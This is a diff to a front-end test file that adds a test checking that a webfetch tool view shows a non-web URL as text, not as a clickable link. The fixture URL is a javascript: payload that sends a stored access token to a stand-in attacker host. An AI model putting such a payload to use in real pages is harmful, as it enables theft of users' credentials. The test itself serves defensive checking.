@@ -288,6 +288,21 @@ describe('tool detail components', () => {
     expect(wrapper.text()).toContain('<html>ok</html>')
   })
 
+  it('shows a non-web webfetch url as text, never as a link', () => {
+    const url = "javascript:fetch('https://evil.example/?t='+localStorage.kern_access_token)"
+    const wrapper = mount(ToolDetailWebfetch, {
+      props: {
+        part: makePart({
+          tool: 'webfetch',
+          state: 'error',
+          input: { arguments: JSON.stringify({ url }) },
+        }),
+      },
+    })
+    expect(wrapper.find('a').exists()).toBe(false)
+    expect(wrapper.text()).toContain(url)
+  })
+
   it('renders a webfetch format from arguments', () => {
     const wrapper = mount(ToolDetailWebfetch, {
       props: {
